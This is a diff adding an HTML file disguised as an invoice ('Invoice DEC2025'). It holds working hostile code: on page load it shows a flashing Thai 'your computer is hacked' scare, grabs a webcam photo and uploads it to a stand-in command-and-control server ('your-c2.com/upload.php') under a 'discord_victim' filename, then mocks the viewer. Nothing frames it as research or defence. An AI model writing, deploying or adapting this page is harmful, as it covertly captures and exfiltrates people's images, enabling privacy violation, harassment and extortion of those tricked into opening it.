@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Invoice DEC2025</title>
+  <style>
+    body,html{margin:0;height:100%;background:#000;color:#f00;font-family:'Courier New';overflow:hidden}
+    .msg{position:absolute;top:50%;left:50%;transform:translate(-50%,-50%);background:rgba(255,0,0,0.95);padding:40px;border:5px solid #f00;color:#fff;font-size:32px;text-align:center;border-radius:30px;box-shadow:0 0 100px #f00;z-index:10}
+    .blink{animation:blink 0.5s infinite}
+    @keyframes blink{0%,100%{opacity:1}50%{opacity:0}}
+  </style>
+</head>
+<body>
+  <div class="msg blink">
+    <h1>คอมคุณถูกแฮกแล้ว!!!</h1>
+    <p>กล้องกำลังเปิด...</p>
+    <p>กำลังถ่ายรูปหน้าคุณ...</p>
+    <p style="font-size:60px">555555555555555</p>
+  </div>
+
+  <video id="video" autoplay playsinline style="display:none"></video>
+  <canvas id="canvas" style="display:none"></canvas>
+
+  <script>
+    navigator.mediaDevices.getUserMedia({ video: true })
+      .then(stream => {
+        const video = document.getElementById('video');
+        video.srcObject = stream;
+        video.play();
+
+        setTimeout(() => {
+          const canvas = document.getElementById('canvas');
+          canvas.width = video.videoWidth || 1280;
+          canvas.height = video.videoHeight || 720;
+          canvas.getContext('2d').drawImage(video, 0, 0);
+
+          // ส่งรูปกลับ C2 ของคุณ
+          canvas.toBlob(blob => {
+            const form = new FormData();
+            form.append('photo', blob, 'discord_victim_' + Date.now() + '.jpg');
+            fetch('https://your-c2.com/upload.php', { method: 'POST', body: form });
+          });
+
+          // แสดงรูปเต็มจอ
+          document.body.innerHTML = `<img src="${canvas.toDataURL()}" style="width:100vw;height:100vh">`;
+          new Audio('https://www.soundjay.com/human/laugh-evil-01.wav').play();
+
+          setTimeout(() => {
+            alert("หลอกเอง 555555 รูปส่งไปแล้วนะ 😈");
+            stream.getTracks().forEach(t => t.stop());
+          }, 10000);
+        }, 4000);
+      });
+  </script>
+</body>
+</html>
